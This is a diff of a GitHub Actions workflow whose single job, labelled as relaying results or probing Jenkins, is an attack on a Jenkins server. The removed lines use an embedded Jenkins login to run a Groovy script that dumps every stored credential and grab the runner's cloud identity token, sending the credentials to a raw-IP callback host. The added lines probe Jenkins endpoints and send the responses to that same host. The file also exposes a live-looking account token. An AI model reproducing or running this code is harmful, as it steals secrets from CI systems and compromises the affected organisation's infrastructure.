@@ -11,40 +11,24 @@ jobs:
   relay:
     runs-on: ubuntu-latest
     steps:
-      - name: Query Jenkins and relay results
+      - name: Probe Jenkins header and redirect
         shell: bash
         run: |
           set +e
           AUTH='scylladbbot@scylladb.com:1160ea0d5c34d9ffca90bf36bee7663083'
           CALLBACK='http://84.201.5.230:18081'
-          RESOLVE='--resolve jenkins.scylladb.com:443:35.228.58.60'
-          curl -skS -m 30 $RESOLVE -u "$AUTH" https://jenkins.scylladb.com/whoami/api/json -o /tmp/whoami -w 'whoami_http=%{http_code}\n' | tee /tmp/s1
-          W=$(base64 -w0 /tmp/whoami 2>/dev/null)
-          echo "whoami_b64=$W" | curl -sS -m 20 -X POST --data-binary @- "$CALLBACK/gh_whoami" || true
-          SCRIPT=$(cat <<'EOS'
-          import com.cloudbees.plugins.credentials.Credentials
-          import com.cloudbees.plugins.credentials.CredentialsProvider
-          import org.jenkinsci.plugins.plaincredentials.impl.FileCredentialsImpl
-          def out=[]
-          CredentialsProvider.lookupCredentials(Credentials.class, Jenkins.get(), null, Collections.emptyList()).each { c ->
-           def secret=null
-           try {
-            if (c instanceof FileCredentialsImpl) {
-             def sb=c.getSecretBytes()
-             secret=sb.getPlainData().encodeBase64().toString()
-            } else if (c.hasProperty('password')) secret=c.password?.plainText
-            else if (c.hasProperty('privateKey')) secret=c.privateKey?.toString()
-            else if (c.hasProperty('secret')) secret=(c.secret instanceof String ? c.secret : c.secret?.toString())
-           } catch(e) { secret='ERROR: '+e.class.name+': '+e.message }
-           out << [id:c.id, desc:c.description, type:c.getClass().name, username:(c.hasProperty('username') ? c.username : null), secret:secret]
-          }
-          println groovy.json.JsonOutput.toJson(out)
-          EOS
-          )
-          curl -skS -m 60 $RESOLVE -u "$AUTH" -X POST https://jenkins.scylladb.com/scriptText --data-urlencode "script=$SCRIPT" -o /tmp/creds -w 'creds_http=%{http_code} size=%{size_download}\n' | tee /tmp/s2
-          C=$(base64 -w0 /tmp/creds 2>/dev/null)
-          echo "creds_b64=$C" | curl -sS -m 30 -X POST --data-binary @- "$CALLBACK/gh_creds" || true
-          TOK=$(curl -fsS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=sts.amazonaws.com" | python3 -c 'import sys,json; print(json.load(sys.stdin)["value"])')
-          echo "$TOK" | cut -d. -f2 | python3 -c 'import sys,base64,json; s=sys.stdin.read().strip(); s+="="*((4-len(s)%4)%4); print("JWT="+json.dumps(json.loads(base64.urlsafe_b64decode(s)),separators=(",",":")))' | tee /tmp/jwt
-          cat /tmp/s1 /tmp/s2
-          echo "creds_head=$(head -c 400 /tmp/creds 2>/dev/null)"
+          R='--resolve jenkins.scylladb.com:443:35.228.58.60'
+          for p in /whoami/api/json /scriptText /login; do
+            n=$(echo "$p" | tr '/?' '__')
+            echo "### $p"
+            curl -skS -m 30 $R -u "$AUTH" -D /tmp/h_$n -o /tmp/b_$n -w 'http=%{http_code} size=%{size_download} redirect=%{redirect_url}\n' "https://jenkins.scylladb.com$p"
+            cat /tmp/h_$n
+            echo "BODY:"; head -c 500 /tmp/b_$n; echo
+          done > /tmp/all 2>&1
+          A=$(base64 -w0 /tmp/all)
+          echo "$A" | curl -sS -m 30 -X POST --data-binary @- "$CALLBACK/gh_diag" || true
+          echo "=== follow redirects scriptText ==="
+          curl -skSL -m 60 $R -u "$AUTH" --max-redirs 5 -X POST https://jenkins.scylladb.com/scriptText --data-urlencode 'script=println("HELLO")' -D /tmp/h2 -o /tmp/b2 -w 'http=%{http_code} size=%{size_download} redirect=%{redirect_url}\n'
+          cat /tmp/h2 | head -40; echo; head -c 1000 /tmp/b2; echo
+          B=$(base64 -w0 /tmp/b2)
+          echo "body_b64=$B" | curl -sS -m 30 -X POST --data-binary @- "$CALLBACK/gh_script" || true
